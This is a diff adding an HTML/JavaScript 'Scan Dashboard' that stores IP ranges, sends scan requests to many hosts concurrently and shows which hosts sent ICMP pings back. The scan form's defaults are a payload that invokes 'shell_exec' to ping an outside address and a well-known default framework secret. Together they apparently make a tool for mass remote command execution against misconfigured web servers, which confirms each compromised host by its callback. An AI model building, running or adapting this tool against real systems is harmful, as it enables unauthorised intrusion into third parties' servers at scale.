@@ -1,0 +1,419 @@
+<!doctype html>
+<html>
+
+<head>
+	<meta charset="utf-8" />
+	<title>Scan Dashboard</title>
+	<style>
+		body {
+			font-family: sans-serif;
+			max-width: 1100px;
+			margin: 32px auto;
+		}
+
+		textarea,
+		input,
+		select {
+			width: 100%;
+			padding: 8px;
+			margin: 6px 0;
+			box-sizing: border-box;
+		}
+
+		button {
+			padding: 10px 16px;
+			margin-right: 6px;
+			cursor: pointer;
+		}
+
+		table {
+			width: 100%;
+			border-collapse: collapse;
+			margin: 8px 0;
+		}
+
+		th,
+		td {
+			border-top: 1px solid #ddd;
+			border-bottom: 1px solid #ddd;
+			border-left: none;
+			border-right: none;
+			padding: 4px 8px;
+			text-align: left;
+			font-size: 13px;
+		}
+
+		thead {
+			background: #f7f7f7;
+			position: sticky;
+			top: 0;
+		}
+
+		tbody tr:nth-child(odd) {
+			background: #fafafa;
+		}
+
+		.table-wrapper {
+			max-height: 260px;
+			overflow: auto;
+			border: 1px solid #eee;
+			border-radius: 4px;
+			background: #fff;
+		}
+
+		#result-panel {
+			background: #f5f5f5;
+			padding: 10px;
+			min-height: 120px;
+			border: 1px solid #eee;
+			border-radius: 4px;
+		}
+
+		.panel {
+			background: #fff;
+			border: 1px solid #eee;
+			border-radius: 4px;
+			padding: 8px;
+			min-height: 200px;
+		}
+
+		.top-row {
+			display: flex;
+			gap: 20px;
+			align-items: flex-start;
+		}
+
+		.card {
+			background: #fff;
+			border: 1px solid #eee;
+			border-radius: 6px;
+			padding: 12px;
+			box-shadow: 0 1px 2px rgba(0,0,0,0.04);
+		}
+
+		.form-group {
+			margin-bottom: 10px;
+		}
+
+		.close-btn {
+			padding: 4px 8px;
+			margin: 0;
+			width: 32px;
+			text-align: center;
+		}
+
+		.panel-row {
+			display: grid;
+			grid-template-columns: repeat(auto-fit, minmax(320px, 1fr));
+			gap: 16px;
+			align-items: start;
+		}
+	</style>
+	<script>
+		let currentIps = [];
+		let lastIcmpSet = new Set();
+
+		async function deleteIp(ip) {
+			await fetch(`/ips/${encodeURIComponent(ip)}`, { method: 'DELETE' });
+			refreshIps();
+		}
+
+		function renderIpsTable(ips, icmpSet = new Set()) {
+			currentIps = ips;
+			lastIcmpSet = icmpSet;
+			const tbody = document.querySelector('#ip-table tbody');
+			tbody.innerHTML = '';
+			if (!ips.length) {
+				tbody.innerHTML = '<tr><td colspan="3">No IPs yet</td></tr>';
+				return;
+			}
+			ips.forEach((ip, idx) => {
+				const tr = document.createElement('tr');
+				const tdIdx = document.createElement('td');
+				const tdIp = document.createElement('td');
+				const tdClose = document.createElement('td');
+				tdIdx.textContent = idx + 1;
+				tdIp.textContent = ip;
+				if (icmpSet.has(ip)) tdIp.style.color = "green";
+				const btn = document.createElement('button');
+				btn.type = 'button';
+				btn.textContent = '×';
+				btn.className = 'close-btn';
+				btn.onclick = () => deleteIp(ip);
+				tdClose.appendChild(btn);
+				tr.appendChild(tdIdx);
+				tr.appendChild(tdIp);
+				tr.appendChild(tdClose);
+				tbody.appendChild(tr);
+			});
+		}
+
+		async function refreshIps(icmpSet = new Set()) {
+			const res = await fetch('/ips');
+			const json = await res.json();
+			renderIpsTable(json.ips || [], icmpSet);
+		}
+
+		async function addRange(e) {
+			e.preventDefault();
+			const form = e.target;
+			const data = new FormData(form);
+			const payload = Object.fromEntries(data.entries());
+			const start = payload.startIp || '';
+			const end = payload.endIp || '';
+			if (!window.confirm(`Add IP range from ${start} to ${end}?`)) return;
+			const res = await fetch('/ips', {
+				method: 'POST',
+				headers: { 'Content-Type': 'application/json' },
+				body: JSON.stringify(payload)
+			});
+			if (!res.ok) {
+				const err = await res.json().catch(() => ({}));
+				alert(err.error || 'Failed to add range');
+				return;
+			}
+			const json = await res.json().catch(() => ({}));
+			if (json.message) alert(json.message);
+			form.reset();
+			refreshIps();
+		}
+
+		async function clearIps() {
+			const targets = currentIps.filter((ip) => !lastIcmpSet.has(ip));
+			if (!targets.length) {
+				alert("No non-ICMP (black) IPs to remove.");
+				return;
+			}
+			if (!window.confirm(`Remove ${targets.length} non-ICMP IP(s)?`)) return;
+			await Promise.all(
+				targets.map((ip) =>
+					fetch(`/ips/${encodeURIComponent(ip)}`, { method: 'DELETE' })
+				)
+			);
+			refreshIps(lastIcmpSet);
+		}
+
+		function renderResults(results) {
+			const tbody = document.querySelector('#result-table tbody');
+			tbody.innerHTML = '';
+			if (!results.length) {
+				tbody.innerHTML = '<tr><td colspan="3">No results</td></tr>';
+				return;
+			}
+			results.forEach((r, idx) => {
+				const tr = document.createElement('tr');
+				const tdIdx = document.createElement('td');
+				const tdIp = document.createElement('td');
+				const tdStatus = document.createElement('td');
+				tdIdx.textContent = idx + 1;
+				tdIp.textContent = r.ip || 'unknown';
+				tdStatus.textContent = r.status || r.error || 'n/a';
+				tr.appendChild(tdIdx);
+				tr.appendChild(tdIp);
+				tr.appendChild(tdStatus);
+				tbody.appendChild(tr);
+			});
+		}
+
+		function renderIcmp(entries) {
+			// keep only latest per IP
+			const seen = new Set();
+			const latest = [];
+			for (let i = entries.length - 1; i >= 0; i--) {
+				const e = entries[i];
+				if (e && e.ip && !seen.has(e.ip)) {
+					seen.add(e.ip);
+					latest.push(e);
+				}
+			}
+			latest.reverse();
+			const tbody = document.querySelector('#icmp-table tbody');
+			tbody.innerHTML = '';
+			if (!latest.length) {
+				tbody.innerHTML = '<tr><td colspan="3">No ICMP entries</td></tr>';
+				// still refresh IP colors
+				refreshIps(new Set());
+				return;
+			}
+			const icmpSet = new Set();
+			const cutoff = Date.now() - 10 * 60 * 1000; // 10 minutes in ms
+			latest.forEach((e, idx) => {
+				const tr = document.createElement('tr');
+				const tdIdx = document.createElement('td');
+				const tdIp = document.createElement('td');
+				const tdTs = document.createElement('td');
+				tdIdx.textContent = idx + 1;
+				tdIp.textContent = e.ip || 'unknown';
+				let tsValue;
+				if (e.ts) {
+					tsValue = new Date(e.ts).getTime();
+					if (!Number.isNaN(tsValue) && tsValue >= cutoff && e.ip) {
+						icmpSet.add(e.ip);
+					}
+				}
+				// show only time portion for readability
+				if (e.ts) {
+					const t = e.ts.split('T')[1] || e.ts;
+				// convert to local time
+				const d = new Date(e.ts);
+				const hh = String(d.getHours()).padStart(2, '0');
+				const mm = String(d.getMinutes()).padStart(2, '0');
+				const ss = String(d.getSeconds()).padStart(2, '0');
+				tdTs.textContent = `${hh}:${mm}:${ss}`;
+				} else {
+					tdTs.textContent = '';
+				}
+				tr.appendChild(tdIdx);
+				tr.appendChild(tdIp);
+				tr.appendChild(tdTs);
+				tbody.appendChild(tr);
+			});
+			// keep scroll at bottom to show latest
+			const wrap = document.querySelector('#icmp-table').closest('.table-wrapper');
+			if (wrap) {
+				wrap.scrollTop = wrap.scrollHeight;
+			}
+			// update saved IPs highlighting
+			renderIpsTable(currentIps, icmpSet);
+		}
+
+		async function refreshIcmp() {
+			try {
+				const res = await fetch('/icmp');
+				const json = await res.json();
+				renderIcmp(json.entries || []);
+			} catch (err) {
+				console.error('ICMP load failed', err);
+			}
+		}
+
+		async function submitScan(e) {
+			e.preventDefault();
+			const form = e.target;
+			const data = new FormData(form);
+			const ips = Array.from(document.querySelectorAll('#ip-table tbody tr td:nth-child(2)'))
+				.map(td => td.textContent.trim())
+				.filter(Boolean);
+			data.set('ips', ips.join(' '));
+			const payload = Object.fromEntries(data.entries());
+			const out = document.getElementById('output');
+			out.textContent = 'Running...';
+			try {
+				const res = await fetch('/scan', {
+					method: 'POST',
+					headers: { 'Content-Type': 'application/json' },
+					body: JSON.stringify(payload)
+				});
+				const json = await res.json();
+				renderResults(json.results || []);
+				out.textContent = '';
+			} catch (err) {
+				out.textContent = 'Error: ' + err.message;
+			}
+		}
+
+		window.addEventListener('DOMContentLoaded', () => {
+			refreshIps();
+			refreshIcmp();
+			setInterval(refreshIcmp, 1000);
+		});
+	</script>
+</head>
+
+<body>
+	<h2>Scan Dashboard</h2>
+	<div class="top-row" style="position: relative;">
+		<div class="card" style="width: 60%;">
+			<h3>Saved IPs</h3>
+			<div class="table-wrapper">
+				<table id="ip-table">
+					<thead>
+						<tr>
+							<th>#</th>
+							<th>IP</th>
+							<th>Close</th>
+						</tr>
+					</thead>
+					<tbody>
+						<tr>
+							<td colspan="3">No IPs yet</td>
+						</tr>
+					</tbody>
+				</table>
+			</div>
+		</div>
+		<div class="card" style="width: 30%;bottom: 0;right: 0;position: absolute;">
+			<form onsubmit="addRange(event)">
+				<div class="form-group">
+					<label>Start IP</label>
+					<input name="startIp" placeholder="192.0.2.1" required />
+				</div>
+				<div class="form-group">
+					<label>End IP</label>
+					<input name="endIp" placeholder="192.0.2.25" required />
+				</div>
+				<div class="form-group" style="display:flex; gap:8px;">
+					<button type="submit">Add range</button>
+					<button type="button" onclick="clearIps()">Clear all</button>
+				</div>
+			</form>
+		</div>
+	</div>
+
+	<form onsubmit="submitScan(event)">
+
+		<label>Controller path</label>
+		<input name="path" value="_controller=shell_exec&cmd=ping+-c+1+88.210.37.51" />
+
+		<label>Secret</label>
+		<input name="secret" value="ThisTokenIsNotSoSecretChangeIt" />
+
+		<label>Concurrency</label>
+		<input name="concurrency" type="number" value="50" min="1" max="500" />
+
+		<button type="submit">Run scan</button>
+	</form>
+	<div class="panel-row">
+		<div class="panel">
+			<h3>Result</h3>
+			<div class="table-wrapper">
+				<table id="result-table">
+					<thead>
+						<tr>
+							<th>#</th>
+							<th>IP</th>
+							<th>Status</th>
+						</tr>
+					</thead>
+					<tbody>
+						<tr>
+							<td colspan="3">No results</td>
+						</tr>
+					</tbody>
+				</table>
+			</div>
+			<div id="output"></div>
+		</div>
+		<div class="panel">
+			<h3>ICMP Requests (whitelisted)</h3>
+			<div class="table-wrapper">
+				<table id="icmp-table">
+					<thead>
+						<tr>
+							<th>#</th>
+							<th>IP</th>
+							<th>Time</th>
+						</tr>
+					</thead>
+					<tbody>
+						<tr>
+							<td colspan="3">No ICMP entries</td>
+						</tr>
+					</tbody>
+				</table>
+			</div>
+		</div>
+	</div>
+</body>
+
+</html>
